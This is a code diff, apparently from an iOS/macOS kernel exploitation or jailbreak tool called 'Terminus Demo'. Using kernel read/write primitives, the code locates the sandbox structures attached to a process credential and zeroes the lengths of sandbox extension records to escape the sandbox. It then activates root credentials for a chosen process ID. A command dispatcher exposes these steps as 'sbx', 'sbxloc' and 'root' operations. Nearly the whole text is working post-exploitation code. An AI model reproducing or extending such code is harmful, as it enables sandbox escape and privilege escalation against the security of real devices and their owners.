-    for (size_t i = 0;
-         i < sizeof kLabelOffsets / sizeof kLabelOffsets[0]; i++) {
-        uint32_t off = kLabelOffsets[i];
-        uint64_t label = RCSbxPointer(cred + off);
-        if (!RCPlausibleHeapPointer(label)) {
-            if (label) [out appendFormat:
-                @"[DSH] off=0x%x label=0x%llx rejected\n", off, label];
-            continue;
-        }
-        uint64_t sandbox = RCSbxPointer(label + 0x10);
-        if (!RCPlausibleHeapPointer(sandbox)) {
-            [out appendFormat:
-                @"[DSH] off=0x%x label=0x%llx sandbox=0x%llx rejected\n",
-                off, label, sandbox];
-            continue;
-        }
-        uint64_t set = RCSbxPointer(sandbox + kRCSbxSetOffset);
-        if (!RCPlausibleHeapPointer(set)) {
-            [out appendFormat:
-                @"[DSH] off=0x%x label=0x%llx sandbox=0x%llx set=0x%llx rejected\n",
-                off, label, sandbox, set];
-            continue;
-        }
+    RCSbxLocation loc;
+    BOOL found = NO;
+    if (dshDir.length)
+        found = RCLocateSandbox(cred, dshDir.fileSystemRepresentation, NO,
+                                &loc, out, @"DSH");
+    if (found) {
         [out appendFormat:
-            @"[DSH] try cr_label+0x%x label=0x%llx sandbox=0x%llx set=0x%llx\n",
-            off, label, sandbox, set];
-        extension = RCWalkDshExtensions(set, out, &lengthAddr, extPath,
-                                        sizeof extPath);
-        if (extension) break;
-    }
-
-    if (extension) {
-        uint64_t len = 0;
-        RCSbxRead(lengthAddr, &len, sizeof len);
-        [out appendFormat:
-            @"[DSH] target ext=0x%llx path=%s len_addr=0x%llx before=0x%llx\n",
-            extension, extPath, lengthAddr, len];
-        RCZeroU64(lengthAddr, out, @"dsh_ext_length");
+            @"[DSH] labelOff=0x%x label=0x%llx sandbox=0x%llx set=0x%llx first_ext=0x%llx path=%s\n",
+            loc.labelOffset, loc.label, loc.sandbox, loc.set,
+            loc.first.extension, loc.first.path];
+        RCExtRecord records[8] = {0};
+        int matches = RCCollectExtensions(loc.set,
+            dshDir.fileSystemRepresentation, NO, records, 8, out, @"DSH", NO);
+        for (int i = 0; i < matches && i < 8; i++) {
+            uint64_t len = 0;
+            RCSbxRead(records[i].lengthAddress, &len, sizeof len);
+            [out appendFormat:
+                @"[DSH] clear ext[%d]=0x%llx len_addr=0x%llx before=0x%llx path=%s\n",
+                i, records[i].extension, records[i].lengthAddress, len,
+                records[i].path];
+            if (len != 0)
+                RCZeroU64(records[i].lengthAddress, out, @"dsh_ext_len");
+        }
     } else {
-        [out appendString:@"[DSH] FAIL: no armed /tmp extension in DSH sandbox\n"];
+        [out appendString:
+            @"[DSH] FAIL: no extension record matching the DSH container\n"];
     }
 
     RCActivateRootCred(cred, out, @"dsh");
+    RCProgress(@"dsh done");
     return out;
 }
 
 static NSString *RCDemoRunKernelCommands(NSString *text, KRWInfo info)
 {
     NSMutableString *out = [NSMutableString string];
+    int mte = 0;
+    size_t mteSize = sizeof mte;
+    sysctlbyname("hw.optional.arm.FEAT_MTE", &mte, &mteSize, NULL, 0);
     [out appendFormat:@"# Terminus Demo kernel commands\n"
-        @"# base=0x%llx slide=0x%llx caps=0x%llx\n",
-        info.kernelBase, info.kernelSlide, info.capabilities];
-    BOOL bulk = krw_kread_bulk_session_begin() == KRWStatusOK;
-    [out appendFormat:@"# bulk_session=%d\n", bulk ? 1 : 0];
+        @"# base=0x%llx slide=0x%llx caps=0x%llx mte=%d\n",
+        info.kernelBase, info.kernelSlide, info.capabilities, mte];
+    RCProgress(@"cmd begin mte=%d", mte);
     for (NSString *raw in [text componentsSeparatedByString:@"\n"]) {
         NSString *line = [raw stringByTrimmingCharactersInSet:
             NSCharacterSet.whitespaceAndNewlineCharacterSet];
@@ -832,8 +1014,10 @@ static NSString *RCDemoRunKernelCommands(NSString *text, KRWInfo info)
                 continue;
             }
             [out appendString:RCDemoHexDump(cBuf, sizeof(cBuf), cred)];
+        } else if ([op isEqualToString:@"sbxloc"]) {
+            [out appendString:RCSbxRun(info, YES)];
         } else if ([op isEqualToString:@"sbx"]) {
-            [out appendString:RCSbxRun(info)];
+            [out appendString:RCSbxRun(info, NO)];
         } else if ([op isEqualToString:@"root"]) {
             pid_t target = tok.count >= 2 ?
                 (pid_t)strtoul(tok[1].UTF8String, NULL, 0) : getpid();
@@ -846,7 +1030,7 @@ static NSString *RCDemoRunKernelCommands(NSString *text, KRWInfo info)
             [out appendFormat:@"unknown: %@\n", line];
         }
     }
-    if (bulk) krw_kread_bulk_session_end();
+    RCProgress(@"cmd done");
     return out;
 }
 
